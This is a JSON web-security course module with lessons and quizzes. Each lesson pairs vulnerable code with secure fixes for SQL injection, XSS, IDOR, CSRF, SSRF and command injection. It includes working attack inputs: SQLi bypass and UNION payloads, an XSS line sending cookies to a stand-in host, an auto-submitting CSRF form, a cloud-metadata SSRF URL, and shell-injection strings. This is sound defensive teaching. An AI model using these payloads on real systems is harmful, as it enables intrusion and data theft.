@@ -1,0 +1,236 @@
+{
+  "slug": "cybersecurity-web",
+  "title": "Web Exploitation & Defense",
+  "domain": "cyber",
+  "summary": "A hands-on, ethics-first tour of common web vulnerabilities where you exploit each flaw in a self-hosted lab, then fix it with secure code.",
+  "order": 6,
+  "lessons": [
+    {
+      "slug": "how-the-web-works-for-hackers",
+      "title": "How the Web Works for Hackers",
+      "kind": "read",
+      "body": "Before you can find or fix a web vulnerability, you must see the web the way an attacker does: as a stream of HTTP requests and responses that you fully control on the client side. Every click, form submission, and API call is just text you can read, replay, and modify with tools like your browser's DevTools, curl, or an intercepting proxy (e.g., Burp Suite or OWASP ZAP) pointed at a lab you own.\n\nAn HTTP request has a method (GET, POST, PUT, DELETE), a path, headers, and an optional body:\n\n```\nPOST /login HTTP/1.1\nHost: lab.local\nContent-Type: application/x-www-form-urlencoded\nCookie: session=abc123\n\nusername=alice&password=hunter2\n```\n\nThe critical insight: the client controls everything in that request. Headers, cookies, and body fields are all user input. Any security decision the server makes by trusting client-supplied data can be bypassed.\n\nHTTP is stateless, so servers use cookies and sessions to remember who you are. On login, the server creates a session and sends back a cookie:\n\n```\nSet-Cookie: session=abc123; HttpOnly; Secure; SameSite=Strict\n```\n\nThe browser returns that cookie on every future request, and the server looks up the associated user. Three flags matter for defense: `HttpOnly` blocks JavaScript from reading the cookie (limits XSS theft), `Secure` sends it only over HTTPS, and `SameSite` limits cross-site sending (limits CSRF).\n\nA vulnerable server might trust a client-set role field:\n\n```javascript\n// VULNERABLE: trusts a cookie the client can edit\nconst role = req.cookies.role; // \"user\" ... or \"admin\"?\nif (role === 'admin') showAdminPanel();\n```\n\nAn attacker simply edits the cookie to `role=admin`. The fix is to store trust server-side and derive identity from an opaque, signed session:\n\n```javascript\n// FIXED: role is looked up server-side from the session\nconst user = await db.getUserBySession(req.session.id);\nif (user && user.role === 'admin') showAdminPanel();\n```\n\nRoot cause: trusting client-controlled data for security decisions. The session ID should be random, unguessable, and meaningful only as a lookup key the server maps to real state.\n\nYou will also meet status codes (200 OK, 302 redirect, 403 forbidden, 500 error) and response headers that harden the browser, such as `Content-Security-Policy` and `Strict-Transport-Security`. Learn to read them; they tell you what defenses exist.\n\nIn the recon lab, try: open DevTools, watch the Network tab as you log in, then re-send the login request with modified cookies and body fields to see which values the server actually trusts. Notice how changing a hidden form field or an ID in the URL changes the response. That instinct, treating every request as attacker-controlled, is the foundation for every lesson that follows. Always work only against targets you own or are explicitly authorized to test."
+    },
+    {
+      "slug": "sql-injection",
+      "title": "SQL Injection: Exploit and Fix",
+      "kind": "read",
+      "body": "SQL injection (SQLi) happens when user input is concatenated directly into a database query, letting an attacker change the query's meaning. It remains one of the highest-impact web flaws because it can leak entire databases, bypass logins, or modify data.\n\nConsider a login handler that builds SQL from raw input:\n\n```python\n# VULNERABLE: string-built query\nusername = request.form['username']\npassword = request.form['password']\nquery = \"SELECT * FROM users WHERE username = '\" + username + \\\n        \"' AND password = '\" + password + \"'\"\ncursor.execute(query)\n```\n\nIf an attacker submits `' OR '1'='1` as the username, the query becomes:\n\n```sql\nSELECT * FROM users WHERE username = '' OR '1'='1' AND password = ''\n```\n\nBecause `'1'='1'` is always true, the WHERE clause matches rows and the login may succeed without a valid password. Attackers escalate with `UNION SELECT` to pull data from other tables, or use time-based payloads like `' OR SLEEP(5)-- ` to confirm blind injection when no output is visible.\n\nThe root cause is mixing code (SQL syntax) and data (user input) in the same string. The database cannot tell where your intended query ends and the attacker's input begins.\n\nThe fix is parameterized queries (prepared statements). You send the query template and the values separately, so the database always treats input as data, never as executable SQL:\n\n```python\n# FIXED: parameterized query\nquery = \"SELECT * FROM users WHERE username = %s AND password = %s\"\ncursor.execute(query, (username, password))\n```\n\nNow `' OR '1'='1` is compared literally as a username string and simply fails to match. The same principle applies in every language:\n\n```javascript\n// FIXED: Node.js with placeholders\ndb.query('SELECT * FROM users WHERE email = ? AND token = ?',\n         [email, token]);\n```\n\nDefense in depth adds more layers. Never store plaintext passwords; hash them with a slow algorithm like bcrypt or Argon2 and compare hashes. Apply least privilege so the app's database account cannot DROP tables or read unrelated schemas. Use an ORM or query builder that parameterizes by default, but stay alert: raw-query escape hatches reintroduce the risk. Validate and whitelist where structure is dynamic (for example, allow only known column names for sorting, since you cannot parameterize identifiers).\n\nInput validation alone is not a fix. Blacklisting quotes or keywords is bypassable through encoding and alternate syntax; parameterization is the reliable control.\n\nIn the SQLi lab, try: submit `' OR '1'='1` in the login form to bypass authentication, then try `' UNION SELECT username, password FROM users-- ` in a search field to observe data exfiltration. Afterward, swap the handler to a parameterized query and confirm the same payloads now fail. Test only against the provided lab or CTF target."
+    },
+    {
+      "slug": "cross-site-scripting",
+      "title": "Cross-Site Scripting (XSS)",
+      "kind": "read",
+      "body": "Cross-site scripting (XSS) lets an attacker run their JavaScript in another user's browser, in the context of a trusted site. With that access an attacker can steal session cookies, log keystrokes, perform actions as the victim, or rewrite the page. XSS comes from putting untrusted input into a page without proper encoding.\n\nThere are three main types. Reflected XSS bounces input straight back in a response (often via a search or error parameter). Stored XSS persists the payload in a database, so it fires for everyone who views it (comments, profiles, messages), making it especially dangerous. DOM-based XSS occurs entirely in client-side JavaScript that writes untrusted data into the DOM.\n\nA vulnerable comment feature might render user text directly into HTML:\n\n```javascript\n// VULNERABLE: raw input placed into HTML\napp.get('/search', (req, res) => {\n  res.send('<p>Results for: ' + req.query.q + '</p>');\n});\n```\n\nIf a user submits `q=<script>fetch('//evil.lab/c?'+document.cookie)</script>`, the browser executes it as code, sending the victim's cookies to the attacker. In a stored case, the same script saved as a comment runs for every visitor.\n\nThe root cause is treating user input as trusted markup: the data is interpreted as active content instead of inert text.\n\nThe primary fix is context-aware output encoding. Encode data for the exact context where it appears (HTML body, attribute, JavaScript, URL). In HTML context, characters like `<`, `>`, `&`, and `\"` become entities:\n\n```javascript\n// FIXED: escape for HTML context\nfunction escapeHtml(s) {\n  return s.replace(/&/g, '&amp;').replace(/</g, '&lt;')\n          .replace(/>/g, '&gt;').replace(/\"/g, '&quot;');\n}\nres.send('<p>Results for: ' + escapeHtml(req.query.q) + '</p>');\n```\n\nBetter still, use a framework that auto-escapes. React, for example, escapes text by default; the risk returns only if you call `dangerouslySetInnerHTML`. In templating engines prefer auto-escaped output (`{{ value }}` in many engines) over raw output (`{{{ value }}}`).\n\nAdd a Content Security Policy (CSP) as defense in depth. A CSP restricts where scripts may load from and can block inline scripts, so even an injected payload fails to execute:\n\n```\nContent-Security-Policy: default-src 'self'; script-src 'self'; object-src 'none'\n```\n\nAlso set `HttpOnly` on session cookies so injected script cannot read them, and if you must allow rich text, sanitize HTML with a vetted library (such as DOMPurify) using an allowlist of safe tags.\n\nIn the XSS lab, try: submit `<script>alert(document.domain)</script>` in a comment or search field and watch it execute; then post a stored payload and reload to see it fire for other users. Apply output encoding and a CSP, and confirm the same payloads render as harmless text. Only test the provided lab target."
+    },
+    {
+      "slug": "authentication-and-session-flaws",
+      "title": "Authentication and Session Flaws (IDOR, Broken Auth)",
+      "kind": "read",
+      "body": "Authentication proves who you are; authorization decides what you may do. Many breaches come from getting these wrong: weak login flows, guessable sessions, and missing access checks. Two families dominate: broken authentication and broken access control, including Insecure Direct Object References (IDOR).\n\nIDOR occurs when an app exposes a reference to an object (a database ID, filename, or account number) and fails to verify that the requesting user is allowed to access it. Consider an endpoint that returns an invoice by ID:\n\n```python\n# VULNERABLE: no ownership check\n@app.get('/invoice/<int:id>')\ndef invoice(id):\n    return db.get_invoice(id)  # returns ANY invoice\n```\n\nA logged-in user requests `/invoice/1001`, then simply changes the URL to `/invoice/1002` and reads someone else's invoice. The server authenticated the user but never checked authorization for that specific object.\n\nThe fix is to enforce ownership (or role) on every object access, scoping queries to the current user:\n\n```python\n# FIXED: scope to the authenticated user\n@app.get('/invoice/<int:id>')\n@login_required\ndef invoice(id):\n    inv = db.get_invoice(id)\n    if not inv or inv.owner_id != current_user.id:\n        abort(403)\n    return inv\n```\n\nRoot cause of IDOR: relying on the obscurity of an identifier instead of an explicit server-side authorization check. Never assume a user cannot guess or enumerate an ID.\n\nBroken authentication covers weaknesses in the login and session lifecycle: permitting weak or breached passwords, no rate limiting (enabling credential stuffing and brute force), predictable or long-lived session tokens, and failing to rotate the session ID after login (session fixation). A common flaw is comparing passwords in plaintext or leaking which step failed:\n\n```javascript\n// VULNERABLE: plaintext compare, reveals valid usernames\nif (user && user.password === input) login();\nelse if (!user) msg = 'No such user';  // user enumeration\n```\n\nHarden it: hash with bcrypt or Argon2, use a constant-time compare via the library, return a generic error, throttle attempts, and issue a fresh session on success:\n\n```javascript\n// FIXED\nconst ok = user && await bcrypt.compare(input, user.hash);\nif (!ok) return fail('Invalid username or password');\nawait req.session.regenerate(); // prevent fixation\n```\n\nLayer in defenses: enforce multi-factor authentication for sensitive accounts, set short session timeouts with idle expiry, and check authorization on every request, not just at login. Prefer opaque random tokens (128+ bits) for sessions. For access control, adopt a deny-by-default model and centralize checks so no endpoint is accidentally left open.\n\nIn the auth lab, try: log in as a low-privilege user, then increment or swap the numeric ID in a URL or API call (for example `/invoice/1001` to `/invoice/1002`) to test for IDOR. Try logging in and confirm whether your session cookie changes value; if it does not, session fixation may be possible. Then add ownership checks and session regeneration and re-test. Use only the authorized lab environment."
+    },
+    {
+      "slug": "cross-site-request-forgery",
+      "title": "Cross-Site Request Forgery (CSRF)",
+      "kind": "read",
+      "body": "Cross-site request forgery (CSRF) tricks a logged-in victim's browser into sending a state-changing request to a site where they are authenticated, without their intent. Because browsers automatically attach cookies to requests for a domain, a malicious page can cause the victim's browser to perform actions, such as changing an email, transferring funds, or updating a password, using the victim's session.\n\nConsider an endpoint that changes the account email based only on the session cookie:\n\n```html\n<!-- VULNERABLE: state change with no anti-CSRF control -->\n<form action=\"https://bank.lab/account/email\" method=\"POST\">\n  <input name=\"email\" value=\"new@example.com\">\n</form>\n```\n\nAn attacker hosts a page on `evil.lab` with a hidden, auto-submitting form (or an image tag for GET-based actions):\n\n```html\n<body onload=\"document.forms[0].submit()\">\n  <form action=\"https://bank.lab/account/email\" method=\"POST\">\n    <input type=\"hidden\" name=\"email\" value=\"attacker@evil.lab\">\n  </form>\n</body>\n```\n\nWhen a logged-in victim visits that page, their browser sends the POST with their `bank.lab` session cookie attached, and the server, seeing a valid session, processes the change. The victim never clicked anything meaningful.\n\nThe root cause: the server authenticates the request solely by an ambient credential (the cookie) that the browser sends automatically, and it cannot distinguish a request the user intended from one forged by another site.\n\nThe standard fix is a synchronizer CSRF token: a random, per-session (or per-request) secret that the server embeds in forms and verifies on submission. Because a cross-origin attacker cannot read your site's HTML (blocked by the same-origin policy), they cannot know the token.\n\n```python\n# FIXED: issue and verify a CSRF token\ntoken = secrets.token_urlsafe(32)\nsession['csrf'] = token  # embed <input name=csrf value=token> in the form\n\n@app.post('/account/email')\ndef change_email():\n    if request.form.get('csrf') != session.get('csrf'):\n        abort(403)\n    update_email(current_user, request.form['email'])\n```\n\nSet the `SameSite` cookie attribute as a strong additional layer. `SameSite=Lax` (a common default) stops cookies from being sent on most cross-site POSTs, and `SameSite=Strict` is tighter:\n\n```\nSet-Cookie: session=...; HttpOnly; Secure; SameSite=Lax\n```\n\nOther defenses: require re-authentication or a current-password check for sensitive changes, verify the `Origin`/`Referer` header on state-changing requests, and never perform state changes via GET. For token-based APIs that send credentials in an `Authorization` header rather than a cookie, classic CSRF does not apply, because the browser does not attach that header automatically; the risk is specific to cookie-based, ambient authentication.\n\nIn the CSRF lab, try: while logged into the lab app, open a separate attacker page that auto-submits a form to a state-changing endpoint and confirm the action succeeds. Then enable CSRF tokens and `SameSite` cookies and verify the forged request is now rejected with a 403. Only exercise this against the provided lab."
+    },
+    {
+      "slug": "ssrf-and-command-injection",
+      "title": "SSRF and Command Injection Basics",
+      "kind": "read",
+      "body": "Two server-side injection flaws let an attacker abuse the trust and reach of your backend: Server-Side Request Forgery (SSRF) and OS command injection. Both stem from passing untrusted input into a powerful operation without validation.\n\nSSRF happens when an app fetches a URL supplied by the user, letting the attacker make the server issue requests on their behalf. The danger is that the server often sits inside a trusted network and can reach internal services, admin panels, or cloud metadata endpoints that the attacker cannot reach directly.\n\n```python\n# VULNERABLE: server fetches an attacker-controlled URL\n@app.get('/fetch')\ndef fetch():\n    url = request.args['url']\n    return requests.get(url).text\n```\n\nAn attacker requests `/fetch?url=http://169.254.169.254/latest/meta-data/` to pull cloud instance metadata (potentially credentials), or `http://localhost:6379/` to poke an internal service. The root cause is trusting a user-supplied destination for a server-initiated request.\n\nDefenses combine an allowlist with network controls. Validate that the target is one of a small set of approved hosts, resolve the hostname and reject private/loopback/link-local ranges, and disable redirects that could bypass checks:\n\n```python\n# FIXED: allowlist + block internal ranges\nALLOWED = {'images.trusted.lab'}\nhost = urlparse(url).hostname\nif host not in ALLOWED:\n    abort(400)\nip = ipaddress.ip_address(socket.gethostbyname(host))\nif ip.is_private or ip.is_loopback or ip.is_link_local:\n    abort(400)\nreturn requests.get(url, allow_redirects=False, timeout=3).text\n```\n\nAt the network layer, block egress from the app to internal ranges and metadata IPs so a bypass still fails.\n\nCommand injection occurs when user input is passed into a shell command, letting an attacker chain their own commands with `;`, `|`, `&&`, or backticks.\n\n```python\n# VULNERABLE: shell string built from input\nhost = request.args['host']\nos.system('ping -c 1 ' + host)\n```\n\nInput `host=8.8.8.8; cat /etc/passwd` runs the ping and then the attacker's command. The root cause is the same as SQLi: mixing code and data, here in a shell context.\n\nThe fix is to avoid the shell entirely. Call the program directly with an argument array so input is never parsed as shell syntax:\n\n```python\n# FIXED: no shell, arguments passed as a list\nsubprocess.run(['ping', '-c', '1', host], shell=False,\n               capture_output=True, timeout=5)\n```\n\nAdd validation (for example, confirm `host` matches a hostname or IP pattern) and run with least privilege. Never build shell strings from input, and avoid `shell=True`. Prefer language-native libraries over shelling out at all when possible.\n\nIn the SSRF lab, try: point the fetch parameter at an internal address such as `http://127.0.0.1` or a lab metadata endpoint and observe the internal response. In the command injection lab, try: append `; id` or `| whoami` to an input that feeds a command and watch the extra output appear. Then apply the allowlist and array-based execution fixes and confirm the payloads are rejected. Only test the authorized lab targets."
+    },
+    {
+      "slug": "recon-methodology-and-ethics",
+      "title": "Recon, Methodology, and Responsible Disclosure",
+      "kind": "read",
+      "body": "Skilled testing is methodical, not random payload-throwing. A repeatable methodology helps you cover ground, avoid missing whole vulnerability classes, and, above all, stay within legal and ethical bounds. This lesson ties the track together and is deliberately defensive in framing: everything here assumes an authorized target, a self-hosted lab, or a Capture The Flag (CTF) challenge.\n\nAuthorization first. Never test a system you do not own or lack explicit written permission to assess. Unauthorized testing is illegal in most jurisdictions regardless of intent. Work in environments built for practice: intentionally vulnerable apps you deploy yourself (such as OWASP Juice Shop or DVWA), CTF platforms, and bug bounty programs whose published scope grants permission. Always read and stay inside the scope and rules of engagement.\n\nA typical assessment flow has phases. Reconnaissance and mapping: enumerate the application's surface, its pages, endpoints, parameters, technologies, and roles. Browse the app fully with an intercepting proxy recording traffic so you build a map of every input. Discovery and testing: for each input, reason about which vulnerability classes could apply (injection, XSS, access control, CSRF, SSRF) and test hypotheses one at a time. Verification: confirm a finding with a minimal, safe proof of concept, avoiding actions that damage data or degrade service. Reporting: document what you found and how to fix it.\n\nStructure your thinking around a known framework so coverage is systematic. The OWASP Top 10 and the OWASP Web Security Testing Guide (WSTG) are excellent checklists mapping categories (broken access control, injection, cryptographic failures, security misconfiguration, and more) to concrete tests. Threat modeling before you touch anything, asking what an attacker would want and how they might get it, sharpens where you look.\n\nKeep good notes: request and response pairs, the exact payload, the observed effect, and reproduction steps. Clear evidence turns a vague claim into an actionable, fixable report and is essential for retesting after a fix.\n\nResponsible disclosure is the ethical core. When you find a real vulnerability in someone else's system that you were authorized to test, report it privately to the owner or their security team, give them reasonable time to remediate before any public discussion, and never exploit the flaw beyond what is needed to demonstrate it or use accessed data for gain. Follow a program's disclosure policy and any safe-harbor terms. The goal is to reduce harm, not to prove cleverness.\n\nA quick defender's checklist you can carry into every project: validate and encode all input and output, use parameterized queries and array-based command execution, enforce authorization on every object and action, protect sessions with secure cookie flags and CSRF tokens, restrict server-side requests, and set hardening headers like CSP and HSTS.\n\nIn the methodology lab, try: pick a self-hosted vulnerable app, map every endpoint with a proxy, then work the OWASP Top 10 as a checklist, writing a short report entry (finding, evidence, root cause, fix) for each issue you confirm. Practice the full loop, exploit in the lab, then write the fix, so defense becomes second nature."
+    }
+  ],
+  "quizzes": [
+    {
+      "title": "SQL Injection Check",
+      "lessonSlug": "sql-injection",
+      "questions": [
+        {
+          "prompt": "What is the root cause of SQL injection?",
+          "options": [
+            "Using a database that is too old",
+            "Mixing code (SQL syntax) and data (user input) in the same string",
+            "Storing passwords with bcrypt",
+            "Sending traffic over HTTPS"
+          ],
+          "answer": 1,
+          "explain": "SQLi arises because concatenated input is parsed as part of the query, so the database cannot separate intended SQL from attacker input."
+        },
+        {
+          "prompt": "Which control most reliably prevents SQL injection?",
+          "options": [
+            "Blacklisting the word SELECT in input",
+            "Escaping only single quotes manually",
+            "Parameterized queries / prepared statements",
+            "Hiding the database error messages"
+          ],
+          "answer": 2,
+          "explain": "Parameterized queries send the query template and values separately, so input is always treated as data, never executable SQL. Blacklists are bypassable."
+        },
+        {
+          "prompt": "Submitting ' OR '1'='1 in a vulnerable login form can succeed because:",
+          "options": [
+            "It crashes the server so it fails open",
+            "It makes the WHERE clause always evaluate true, matching a row",
+            "It encrypts the password field",
+            "It resets the admin password"
+          ],
+          "answer": 1,
+          "explain": "The injected condition '1'='1' is always true, so the WHERE clause matches rows and authentication may be bypassed without valid credentials."
+        },
+        {
+          "prompt": "Why is input validation alone insufficient against SQLi?",
+          "options": [
+            "Validation is impossible in modern frameworks",
+            "Blacklists and filters can be bypassed via encoding and alternate syntax",
+            "Validation makes queries slower",
+            "It is fully sufficient and always recommended alone"
+          ],
+          "answer": 1,
+          "explain": "Attackers bypass character/keyword filters using encoding and alternate syntax; parameterization is the dependable control, with validation as defense in depth."
+        },
+        {
+          "prompt": "Which is a good defense-in-depth measure alongside parameterized queries?",
+          "options": [
+            "Grant the app's DB account full admin rights",
+            "Store passwords in plaintext for easy comparison",
+            "Apply least privilege to the database account and hash passwords",
+            "Disable prepared statements to improve speed"
+          ],
+          "answer": 2,
+          "explain": "Least privilege limits damage if a query is abused, and hashing passwords with bcrypt/Argon2 protects credentials even if data leaks."
+        }
+      ]
+    },
+    {
+      "title": "XSS and Output Encoding Check",
+      "lessonSlug": "cross-site-scripting",
+      "questions": [
+        {
+          "prompt": "What makes stored XSS especially dangerous compared to reflected XSS?",
+          "options": [
+            "It only affects the attacker's own browser",
+            "The payload is saved and executes for every user who views the content",
+            "It cannot steal cookies",
+            "It requires physical access to the server"
+          ],
+          "answer": 1,
+          "explain": "Stored XSS persists (e.g., in a comment) and runs automatically for all viewers, giving it broad, repeatable impact."
+        },
+        {
+          "prompt": "What is the primary fix for XSS?",
+          "options": [
+            "Context-aware output encoding of untrusted data",
+            "Trusting input because it came from a logged-in user",
+            "Using GET instead of POST",
+            "Disabling cookies entirely"
+          ],
+          "answer": 0,
+          "explain": "Encoding data for the context where it is rendered (HTML, attribute, JS, URL) makes it inert text rather than executable markup."
+        },
+        {
+          "prompt": "How does a Content Security Policy (CSP) help against XSS?",
+          "options": [
+            "It encrypts the database",
+            "It restricts script sources and can block inline scripts so injected code fails to run",
+            "It automatically fixes SQL injection",
+            "It hides the page source from users"
+          ],
+          "answer": 1,
+          "explain": "A CSP limits where scripts may load from and can forbid inline execution, acting as defense in depth if an injection slips through."
+        },
+        {
+          "prompt": "Why set the HttpOnly flag on session cookies in the context of XSS?",
+          "options": [
+            "It makes cookies load faster",
+            "It prevents JavaScript from reading the cookie, limiting theft via injected scripts",
+            "It encrypts the cookie value",
+            "It blocks all cross-site requests"
+          ],
+          "answer": 1,
+          "explain": "HttpOnly stops client-side scripts from accessing the cookie, so an XSS payload cannot easily exfiltrate the session token."
+        },
+        {
+          "prompt": "In React, when does XSS risk typically reappear?",
+          "options": [
+            "Whenever you render any text",
+            "Only when the server is offline",
+            "When you use dangerouslySetInnerHTML with unsanitized data",
+            "Never, React is immune to all attacks"
+          ],
+          "answer": 2,
+          "explain": "React auto-escapes text by default; the risk returns when you bypass escaping via dangerouslySetInnerHTML without sanitizing the HTML."
+        }
+      ]
+    },
+    {
+      "title": "Access Control, CSRF, and SSRF Check",
+      "lessonSlug": "cross-site-request-forgery",
+      "questions": [
+        {
+          "prompt": "An IDOR vulnerability exists when:",
+          "options": [
+            "Passwords are hashed with bcrypt",
+            "The app exposes an object reference but does not verify the user is authorized for that object",
+            "The site uses HTTPS everywhere",
+            "A CSRF token is present on every form"
+          ],
+          "answer": 1,
+          "explain": "IDOR is missing authorization: the server authenticates the user but never checks that they own or may access the specific object ID requested."
+        },
+        {
+          "prompt": "Why does classic CSRF work against cookie-based sessions?",
+          "options": [
+            "Because browsers automatically attach cookies to requests, so a forged cross-site request carries the victim's session",
+            "Because cookies are stored in plaintext files",
+            "Because HTTPS disables cookies",
+            "Because the attacker steals the password first"
+          ],
+          "answer": 0,
+          "explain": "Cookies are ambient credentials sent automatically by the browser, so the server cannot tell a genuine request from one forged by another site."
+        },
+        {
+          "prompt": "Why can a cross-origin attacker not forge a request that includes a valid CSRF token?",
+          "options": [
+            "Tokens are printed on the network cable",
+            "The same-origin policy blocks the attacker's page from reading your site's HTML to learn the token",
+            "Tokens are the same for every user",
+            "The token is stored in the attacker's browser"
+          ],
+          "answer": 1,
+          "explain": "The synchronizer token lives in your site's response; the same-origin policy prevents another origin from reading it, so it cannot be replayed."
+        },
+        {
+          "prompt": "Which cookie attribute provides strong defense-in-depth against CSRF?",
+          "options": [
+            "SameSite",
+            "Max-Age",
+            "Path",
+            "Domain"
+          ],
+          "answer": 0,
+          "explain": "SameSite=Lax or Strict prevents the browser from sending the session cookie on most cross-site requests, blocking many CSRF attempts."
+        },
+        {
+          "prompt": "Why is SSRF dangerous, and what is a core mitigation?",
+          "options": [
+            "It slows the CPU; mitigate by adding RAM",
+            "The server can reach internal/metadata endpoints on the attacker's behalf; mitigate with an allowlist and blocking private IP ranges",
+            "It only affects static images; mitigate by using PNG",
+            "It reveals the page title; mitigate by hiding titles"
+          ],
+          "answer": 1,
+          "explain": "SSRF abuses the server's network position to reach internal services; validating destinations against an allowlist and rejecting private/loopback/link-local IPs is the core fix."
+        }
+      ]
+    }
+  ]
+}
